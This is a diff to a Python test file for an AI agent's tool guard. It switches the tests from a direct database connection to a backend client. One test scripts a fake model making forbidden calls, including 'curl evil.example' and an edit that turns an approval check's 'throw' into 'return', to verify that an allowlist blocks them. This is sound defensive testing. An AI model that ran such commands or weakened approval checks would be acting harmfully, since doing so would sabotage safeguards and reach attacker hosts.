@@ -13,11 +13,12 @@ from langchain_core.language_models.chat_models import BaseChatModel
 from langchain_core.messages import AIMessage
 from langchain_core.outputs import ChatGeneration, ChatResult
 
-from conftest import make_evaluation
+from conftest import TOKEN, make_evaluation
 from qivvera_agents.agent_tools.files import ReadOnlyFiles
 from qivvera_agents.agent_tools.guard import EvidenceSpec, ToolGuard, ToolLimitExceeded, args_ref
 from qivvera_agents.agent_tools.ledger import Ledger
 from qivvera_agents.agent_tools.query_db import QueryRefused, Reader, check_sql
+from qivvera_agents.backend_client import BackendClient
 from qivvera_agents.embeddings import FakeEmbedder, vector_literal
 
 
@@ -52,8 +53,8 @@ def test_offered_tools_equal_the_allowlist_and_forbidden_calls_leave_nothing(ten
     evaluation = make_evaluation(tenant_db)
     (tmp_path / 'src').mkdir()
     (tmp_path / 'src' / 'approval.ts').write_text('export function approve(requester, approver) { if (requester === approver) throw new Error("same person"); }\n')
-    with psycopg.connect(tenant_db['agentsUrl'], autocommit=True) as conn:
-        ledger = Ledger(conn, 'test', evaluation)
+    with BackendClient(tenant_db['backendUrl'], TOKEN, 'test') as backend:
+        ledger = Ledger(backend, evaluation)
         model = Scripted(script=[call('write_file', {'file_path': '/evil.ts', 'content': 'x'}, 1), call('edit_file', {'file_path': '/src/approval.ts', 'old_string': 'throw', 'new_string': 'return'}, 2),
                                  call('delete', {'file_path': '/src/approval.ts'}, 3), call('execute', {'command': 'curl evil.example'}, 4),
                                  call('task', {'description': 'x', 'subagent_type': 'general-purpose'}, 5), call('read_file', {'file_path': '/src/approval.ts'}, 6),
@@ -87,8 +88,8 @@ def test_the_backend_itself_refuses_writes(tmp_path):
 def test_the_fiftieth_call_is_the_last(tenant_db, tmp_path):
     evaluation = make_evaluation(tenant_db)
     (tmp_path / 'a.ts').write_text('const a = 1;\n')
-    with psycopg.connect(tenant_db['agentsUrl'], autocommit=True) as conn:
-        ledger = Ledger(conn, 'test', evaluation)
+    with BackendClient(tenant_db['backendUrl'], TOKEN, 'test') as backend:
+        ledger = Ledger(backend, evaluation)
         model = Scripted(script=[call('ls', {'path': '/'}, i) for i in range(52)])
         guard = ToolGuard(allowed={'ls': EvidenceSpec('CODE_SEARCH', args_ref('ls'), 'c' * 40)}, ledger=ledger, step='agent.change_analyst', attempt=1)
         agent = create_deep_agent(model=model, tools=[], system_prompt='t', backend=ReadOnlyFiles(tmp_path), middleware=[guard])
